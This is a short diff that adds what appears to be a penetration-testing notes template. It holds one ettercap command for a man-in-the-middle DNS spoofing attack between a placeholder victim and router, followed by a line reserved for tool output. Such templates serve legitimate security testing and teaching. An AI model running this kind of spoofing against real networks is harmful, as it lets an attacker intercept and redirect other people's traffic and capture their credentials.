@@ -1,0 +1,2 @@
+ettercap -T -M dns_spoof /victim_ip/ /router_ip/
+# Paste tool output and notes here
